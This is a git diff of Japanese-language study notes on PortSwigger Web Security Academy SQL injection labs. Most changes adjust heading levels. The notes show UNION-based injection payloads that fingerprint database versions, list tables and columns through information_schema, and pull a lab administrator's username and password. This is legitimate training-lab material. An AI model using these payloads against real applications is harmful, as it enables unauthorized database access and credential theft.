@@ -109,11 +109,11 @@ ny1xgw6dwrhpz7ak503k
 
 あとは、administratorとしてログインすればクリアとなる。
 
-## Examining the database in SQL injection attacks
+# Examining the database in SQL injection attacks
 
 DB自体の情報を集める手法について学ぶ。
 
-### Querying the database type and version
+## Querying the database type and version
 
 Union Attackで下記クエリを投げることで、データベースの種類を調べることができる。
 
@@ -124,7 +124,7 @@ Union Attackで下記クエリを投げることで、データベースの種�
 | PostgreSQL | SELECT version()        |
 
 
-##### lab
+### lab
 
 とりあえず、DBの種類を調べてみると、Oracleを使っているようだ。
 ```
@@ -167,7 +167,7 @@ versionを知りたい場合は、そこのnullしないとダメらしい。
 ```
 
 
-#### lab
+### lab
 https://portswigger.net/web-security/sql-injection/examining-the-database/lab-querying-database-version-mysql-microsoft
 
 まずはカラム数を確認する。
@@ -193,7 +193,7 @@ https://portswigger.net/web-security/sql-injection/examining-the-database/lab-qu
 'UNION+SELECT+@@version,null--+
 ```
 
-### Listing the contents of the database
+## Listing the contents of the database
 Oracle以外のDBならinfomation schemaと呼ばれる情報にアクセスできる。
 
 - テーブルの一覧取得
@@ -219,7 +219,7 @@ MyDatabase dbo Users Password varchar
 ```
 
 
-#### lab
+### lab
 
 https://portswigger.net/web-security/sql-injection/examining-the-database/lab-listing-database-contents-non-oracle
 
@@ -256,7 +256,7 @@ administrator
 ```
 
 
-### Equivalent to information schema on Oracle
+## Equivalent to information schema on Oracle
 
 Oracleの場合でも、クエリは異なるがテーブル名一覧、カラム名一覧は取得できる。
 
@@ -267,7 +267,7 @@ SELECT * FROM all_tab_columns WHERE table_name = 'USERS'
 
 ```
 
-#### lab
+### lab
 
 https://portswigger.net/web-security/sql-injection/examining-the-database/lab-listing-database-contents-oracle
 
@@ -343,4 +343,18 @@ PostgreSQL 11.14 (Debian 11.14-1.pgdg90+1) on x86_64-pc-linux-gnu, compiled by g
 users_zmudin
 ```
 
+カラム名を見てみる。
+```
+'union+select+column_name,null+FROM+information_schema.columns+WHERE+table_name='users_zmudin'-- 
 
+username_oyvsbv
+password_mibfgx
+```
+
+それぞれのカラム名で表示してみると、ID/PWが取得できた。
+```
+'union+select+username_oyvsbv,password_mibfgx+FROM+users_zmudin--
+
+administrator
+iebmd14w457mus3eddlg
+```
